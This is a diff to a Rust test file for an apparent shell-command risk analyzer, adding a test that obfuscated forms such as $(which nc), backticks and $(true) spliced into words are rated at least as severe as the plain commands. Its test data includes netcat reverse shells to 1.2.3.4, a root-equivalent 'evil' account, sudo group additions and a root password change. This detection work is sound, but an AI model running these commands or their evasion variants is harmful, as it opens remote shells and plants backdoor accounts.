@@ -35,6 +35,27 @@ fn a_substitution_in_the_middle_keeps_the_command_around_it_at_least_as_0_40_64_
         let got = worst(line);
         assert!(got >= Some(level), "{line}: {got:?}, wanted at least {level:?}");
     }
+}
+
+/// 0.40.67: a word that is only `$(which X)` is X wherever it stands, after `sudo` or `exec` too,
+/// and a substitution beside a word or an operator gives nothing (`$(true)python3`, `|$(true)
+/// chpasswd`, `n$(true)c`): each line is judged at least as the line without it.
+#[test]
+fn a_program_looked_up_after_a_wrapper_and_a_substitution_inside_a_word_are_judged() {
+    for (line, plain) in [
+        ("sudo $(which python3) -c 'import socket'", "sudo python3 -c 'import socket'"),
+        ("exec $(which nc) -e /bin/sh 1.2.3.4 443", "exec nc -e /bin/sh 1.2.3.4 443"),
+        ("sudo `which usermod` -aG sudo anna", "sudo usermod -aG sudo anna"),
+        ("sudo $(command -v useradd) -o -u 0 evil", "sudo useradd -o -u 0 evil"),
+        ("$(true)python3 -c 'import socket'", "python3 -c 'import socket'"),
+        ("echo root:x |$(true) chpasswd", "echo root:x | chpasswd"),
+        ("n$(true)c -e /bin/sh 1.2.3.4 443", "nc -e /bin/sh 1.2.3.4 443"),
+    ] {
+        let level = worst(plain).expect("the plain line is judged");
+        assert!(level >= Severity::High, "{plain}: {level:?}");
+        let got = worst(line);
+        assert!(got >= Some(level), "{line}: {got:?}, wanted at least {level:?}");
+    }
     // the netcat finding names -e again
     let issues = analyze_command("nc $(cat /tmp/ip) 443 -e /bin/sh", &Config::default());
     assert!(issues.iter().any(|i| i.reason.starts_with("netcat with -e")), "{issues:?}");
